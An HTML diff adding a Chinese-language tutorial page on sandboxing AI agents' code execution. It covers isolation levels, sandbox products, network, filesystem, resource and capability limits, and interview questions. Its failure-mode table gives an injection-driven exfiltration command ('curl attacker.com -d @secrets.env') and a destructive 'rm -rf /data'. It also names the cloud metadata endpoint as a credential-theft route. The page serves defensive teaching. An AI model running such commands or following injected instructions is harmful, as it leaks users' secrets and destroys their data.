@@ -1,0 +1,152 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Sandbox 沙箱隔离</title>
+  <link rel="stylesheet" href="../assets/style.css">
+  <style>
+    .worked{background:#161b22;border-left:3px solid var(--ac,#58a6ff);border-radius:0 8px 8px 0;padding:0.9rem 1.1rem;margin:1rem 0;font-size:0.92rem;}
+    .worked h4{margin:0 0 0.5rem;font-size:0.95rem;color:var(--ac,#58a6ff);}
+  </style>
+</head>
+<body>
+<div class="container">
+
+  <nav class="breadcrumb">
+    <a href="../index.html">Index</a>
+    <span class="sep">/</span>
+    <span>48 Sandbox 沙箱隔离</span>
+  </nav>
+
+  <header class="page-header">
+    <span class="tag tag-surface">应用开发</span>
+    <h1>Sandbox：Agent 代码执行的隔离工程</h1>
+    <p class="subtitle">Agent 会写代码、跑脚本、操作文件系统——一旦隔离没做好，一个幻觉就能 rm -rf 生产环境。这一章从"为什么 agent 必须有沙箱"到"隔离强度光谱（进程→容器→microVM→完全 VM）"到"2025 主流方案选型"讲到能落地。零公式、关键词锚定，agent 平台工程师视角。</p>
+    <a class="depth-toggle" href="deep.html">更深一层：syscall 过滤/逃逸防御/多租户隔离/性能开销 &rarr;</a>
+  </header>
+
+  <section class="step">
+    <span class="step-label">为什么</span>
+    <h2>Agent 必须跑在沙箱里</h2>
+    <p class="lead">Chatbot 只产出文字；Agent 不一样——它<strong>执行代码、调 API、读写文件系统、操作数据库</strong>。一旦模型犯错或被注入，动作是真实的、不可逆的。三种典型失败：</p>
+    <table class="comparison">
+      <tr><th>失败模式</th><th>怎么发生</th><th>后果</th></tr>
+      <tr><td><strong>幻觉性破坏</strong></td><td>模型"以为"要清理临时文件，实际 <code>rm -rf /data</code></td><td>生产数据丢失</td></tr>
+      <tr><td><strong>注入性外泄</strong></td><td>间接注入让 agent 执行 <code>curl attacker.com -d @secrets.env</code></td><td>密钥/用户数据外泄</td></tr>
+      <tr><td><strong>资源耗尽</strong></td><td>生成了死循环代码，无限吃 CPU/内存</td><td>节点宕机、影响其他租户</td></tr>
+    </table>
+    <p>没有沙箱，<strong>爆炸半径无上界</strong>。所有 prompt 级防御（<a href="../30_guardrails_safety/index.html" style="color:var(--ac)">guardrails</a>）都能被绕过——沙箱是 prompt 失守后的<strong>最后一道物理隔离</strong>。</p>
+    <div class="callout"><strong>沙箱不是可选的安全加固——对能执行代码的 agent，它是前提条件。</strong>就像 Web 应用不会拿 root 跑一样，agent 的代码执行必须被关在笼子里。区别只在"笼子有多厚"。</div>
+  </section>
+
+  <section class="step">
+    <span class="step-label">光谱</span>
+    <h2>隔离强度光谱：从进程到完整 VM</h2>
+    <div class="fig fig-wide">
+      <svg viewBox="0 0 760 100" xmlns="http://www.w3.org/2000/svg" font-family="Inter, sans-serif">
+        <defs><marker id="ar" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path d="M0 0 L10 5 L0 10z" fill="#484f58"/></marker></defs>
+        <line x1="40" y1="50" x2="720" y2="50" stroke="#30363d" stroke-width="2" marker-end="url(#ar)"/>
+        <text x="380" y="92" text-anchor="middle" fill="#8b949e" font-size="10">隔离强度 →</text>
+        <circle cx="80" cy="50" r="6" fill="#f85149"/><text x="80" y="35" text-anchor="middle" fill="#f85149" font-size="9" font-weight="600">进程</text>
+        <circle cx="220" cy="50" r="6" fill="#d29922"/><text x="220" y="35" text-anchor="middle" fill="#d29922" font-size="9" font-weight="600">Docker</text>
+        <circle cx="380" cy="50" r="6" fill="#58a6ff"/><text x="380" y="35" text-anchor="middle" fill="#58a6ff" font-size="9" font-weight="600">gVisor/nsjail</text>
+        <circle cx="540" cy="50" r="6" fill="#3fb950"/><text x="540" y="35" text-anchor="middle" fill="#3fb950" font-size="9" font-weight="600">Firecracker</text>
+        <circle cx="680" cy="50" r="6" fill="#bc8cff"/><text x="680" y="35" text-anchor="middle" fill="#bc8cff" font-size="9" font-weight="600">完整 VM</text>
+        <text x="80" y="70" text-anchor="middle" fill="#8b949e" font-size="8">共享一切</text>
+        <text x="220" y="70" text-anchor="middle" fill="#8b949e" font-size="8">共享内核</text>
+        <text x="380" y="70" text-anchor="middle" fill="#8b949e" font-size="8">syscall 拦截</text>
+        <text x="540" y="70" text-anchor="middle" fill="#8b949e" font-size="8">独立内核</text>
+        <text x="680" y="70" text-anchor="middle" fill="#8b949e" font-size="8">独立硬件抽象</text>
+      </svg>
+      <div class="fig-caption">从左到右隔离越强、开销越大。agent 平台的甜点区在 gVisor/Firecracker。</div>
+    </div>
+    <table class="comparison">
+      <tr><th>隔离方案</th><th>隔离强度</th><th>启动时间</th><th>性能开销</th><th>适合场景</th></tr>
+      <tr><td>进程（fork/exec）</td><td class="bad">最弱</td><td>&lt;1ms</td><td>几乎无</td><td>可信代码/内部工具</td></tr>
+      <tr><td>Docker 容器</td><td>中等（共享内核）</td><td>~200ms</td><td>低</td><td>多数 agent 任务</td></tr>
+      <tr><td>gVisor / nsjail</td><td>较强（用户态内核/syscall 过滤）</td><td>~300ms</td><td>中（syscall 拦截）</td><td>不可信用户代码</td></tr>
+      <tr><td class="highlight">Firecracker microVM</td><td class="highlight">强（独立内核）</td><td>~125ms</td><td>中低</td><td>多租户/不可信代码</td></tr>
+      <tr><td>完整 VM</td><td>最强</td><td>秒级</td><td>高</td><td>最高安全要求</td></tr>
+    </table>
+    <div class="callout callout-warn"><strong>大多数 agent 平台选 Docker + seccomp/AppArmor 或 Firecracker microVM。</strong>纯 Docker（不加 seccomp/AppArmor）隔离不够——容器共享宿主内核，逃逸漏洞年年有（CVE-2024-21626 等）。跑不可信代码必须加固或上 microVM。</div>
+  </section>
+
+  <section class="step">
+    <span class="step-label">生态</span>
+    <h2>2025 Agent Sandbox 生态选型</h2>
+    <table class="comparison">
+      <tr><th>方案</th><th>定位</th><th>隔离级别</th><th>特点</th></tr>
+      <tr><td><strong>E2B</strong></td><td>专为 AI agent 的云沙箱</td><td>Firecracker microVM</td><td>API-first、文件系统/网络/进程管理全托管、模板可定制、冷启动快</td></tr>
+      <tr><td><strong>Modal</strong></td><td>Serverless GPU/CPU 容器</td><td>gVisor 容器</td><td>冷启动低、适合计算密集 agent 任务、按秒计费</td></tr>
+      <tr><td><strong>Daytona</strong></td><td>开发环境即沙箱</td><td>容器/microVM</td><td>给 coding agent 用（Cursor/Windsurf 集成）、预装 SDK/工具链</td></tr>
+      <tr><td><strong>OpenAI Code Interpreter</strong></td><td>封闭沙箱</td><td>内部容器</td><td>开箱即用但用户无法定制隔离策略</td></tr>
+      <tr><td><strong>Anthropic computer use</strong></td><td>容器化桌面环境</td><td>Docker + 限制</td><td>给 GUI agent 用、带 VNC 可视</td></tr>
+      <tr><td><strong>自建（Docker + gVisor）</strong></td><td>完全自控</td><td>按需配置</td><td>最灵活但运维重、要自己处理安全更新</td></tr>
+    </table>
+    <div class="worked">
+      <h4>选型实例：coding agent 跑用户提交的 Python</h4>
+      需求：用户让 agent 写 Python 并执行。不能在宿主机直接跑（幻觉→破坏）。<br>
+      选择：<strong>E2B</strong> 或自建 Firecracker——每次执行起一个<strong>临时 microVM</strong>，用完销毁（ephemeral）。<br>
+      四个限制同时加：网络白名单（只放行 pip registry）、临时文件系统（执行完即丢）、CPU 1核 + 内存 512MB + 超时 30s、drop 所有 Linux capabilities。<br>
+      结果返回：只把 stdout/stderr/指定输出文件传回 agent 上下文，其余不可见。
+    </div>
+  </section>
+
+  <section class="step">
+    <span class="step-label">四道墙</span>
+    <h2>沙箱的四道隔离墙</h2>
+    <ul>
+      <li><strong>文件系统隔离：</strong>临时文件系统（tmpfs / overlay），只读挂载基础环境，不能看到宿主或其他租户文件。执行完 <strong>整个文件系统销毁</strong>。</li>
+      <li><strong>网络隔离：</strong>默认 <strong>deny-all egress</strong>，按需白名单（如只能访问包管理器 registry）。必须禁止访问云内网 metadata endpoint（<code>169.254.169.254</code>）——那是偷 IAM credential 的经典路径。</li>
+      <li><strong>资源限额：</strong>CPU quota（cgroup cpu.max）、内存上限（memory.max，超了 OOM kill）、最大执行时间（硬超时后强制 SIGKILL）、最大进程数（防 fork bomb）。</li>
+      <li><strong>能力限制：</strong>drop 所有 Linux capabilities、禁止 privilege escalation（no_new_privs）、只读 root filesystem、seccomp 白名单 syscall。</li>
+    </ul>
+    <div class="callout"><strong>四道墙缺一不可。</strong>只做文件隔离不限网络 = agent 能把数据 <code>curl</code> 出去；只限网络不限资源 = 死循环吃光节点 CPU、影响同节点其他租户；只限资源不限 capabilities = 拿到 CAP_NET_RAW 做 ARP spoofing。<strong>每道墙防的是不同逃逸路径。</strong></div>
+  </section>
+
+  <section class="concept">
+    <h2>面试会这么问</h2>
+    <div class="interview-qa" onclick="this.classList.toggle('open')">
+      <div class="question">你设计一个让 agent 跑用户代码的系统，怎么做隔离？</div>
+      <div class="answer"><p>四层同时加：<strong>① 文件系统</strong>——临时 overlay/tmpfs，用完销毁，不碰宿主文件；<strong>② 网络</strong>——默认 deny-all egress，白名单放行必要的（pip registry、指定 API），禁 metadata endpoint；<strong>③ 资源</strong>——cgroup 限 CPU/内存/进程数 + 硬超时 SIGKILL；<strong>④ 能力</strong>——drop all capabilities、no_new_privs、seccomp 白名单 syscall。隔离技术选 <strong>Firecracker microVM</strong>（独立内核，逃逸面极小，~125ms 冷启动）或 <strong>Docker + gVisor</strong>（用户态拦截 syscall）。每次执行 <strong>ephemeral</strong>——用完即毁、不复用实例。</p></div>
+    </div>
+    <div class="interview-qa" onclick="this.classList.toggle('open')">
+      <div class="question">Docker 容器够安全吗？为什么很多平台选 microVM？</div>
+      <div class="answer"><p>纯 Docker <strong>不够</strong>——容器和宿主<strong>共享内核</strong>，内核漏洞可直接逃逸（CVE 年年有）；且默认配置下有些 syscall/capability 没禁，攻击面大。加 seccomp + AppArmor + readonly rootfs 能加固，但本质上攻击面仍是整个 Linux 内核。<strong>Firecracker microVM</strong> 每个实例跑独立精简内核，攻击面缩到极小的 VMM 接口（不是几百万行的 Linux kernel）；而且冷启动才 ~125ms（AWS Lambda 就用它）。多租户/不可信代码场景，microVM 是更安全的选择。</p></div>
+    </div>
+    <div class="interview-qa" onclick="this.classList.toggle('open')">
+      <div class="question">沙箱的性能开销怎么权衡？冷启动怎么优化？</div>
+      <div class="answer"><p>开销来源：<strong>启动延迟</strong>（冷启动创建沙箱）和<strong>运行时 overhead</strong>（syscall 拦截/虚拟化）。权衡策略：① <strong>预热池</strong>——提前起好 N 个 idle 沙箱实例，请求来了直接分配（冷启动→热分配，~5ms）；② <strong>快照恢复</strong>——Firecracker 支持 snapshot，从内存快照恢复比全新启动快；③ <strong>分级隔离</strong>——可信内部工具用轻量进程隔离、不可信用户代码才上 microVM。运行时 overhead：gVisor 对 syscall 密集负载有 ~20% 损耗，Firecracker 对多数负载 &lt;5%。<strong>延迟敏感就用预热池 + Firecracker；成本敏感就用 gVisor 容器。</strong></p></div>
+    </div>
+  </section>
+
+  <section class="concept">
+    <h2>别说错的话</h2>
+    <table class="comparison">
+      <tr><th>别这么说</th><th>为什么错</th></tr>
+      <tr><td class="bad">Docker 隔离够安全</td><td>容器共享宿主内核，逃逸漏洞年年有；不可信代码要 gVisor/Firecracker。</td></tr>
+      <tr><td class="bad">沙箱 = 跑在容器里</td><td>容器只是一种；还有 microVM/gVisor/进程级沙箱。关键是隔离强度匹配威胁等级。</td></tr>
+      <tr><td class="bad">agent 不需要沙箱，做好 prompt 就行</td><td>prompt 防御能被绕过；能执行代码的 agent，沙箱是前提条件不是可选加固。</td></tr>
+      <tr><td class="bad">Firecracker 启动很慢</td><td>~125ms 冷启动，比完整 VM 快一个量级；AWS Lambda 就用它跑数百万并发函数。</td></tr>
+    </table>
+  </section>
+
+  <section class="sources">
+    <h2>Sources</h2>
+    <ul>
+      <li data-idx="1"><a href="https://e2b.dev/docs">E2B — AI Agent Cloud Sandbox 文档</a></li>
+      <li data-idx="2"><a href="https://www.usenix.org/conference/nsdi20/presentation/agache">Agache et al., "Firecracker: Lightweight Virtualization for Serverless", NSDI 2020</a></li>
+      <li data-idx="3"><a href="https://gvisor.dev/docs/">gVisor — Application Kernel for Containers 文档</a></li>
+      <li data-idx="4"><a href="https://modal.com/docs">Modal — Serverless Cloud Compute 文档</a></li>
+      <li data-idx="5"><a href="https://www.daytona.io/docs">Daytona — Standardized Development Environments 文档</a></li>
+    </ul>
+  </section>
+
+  <nav class="page-nav">
+    <a href="../47_crypto_lead_agent/index.html"><span class="nav-label">&larr; 上一篇</span><span class="nav-title">加密交易所 Lead Agent</span></a>
+  </nav>
+
+</div>
+</body>
+</html>
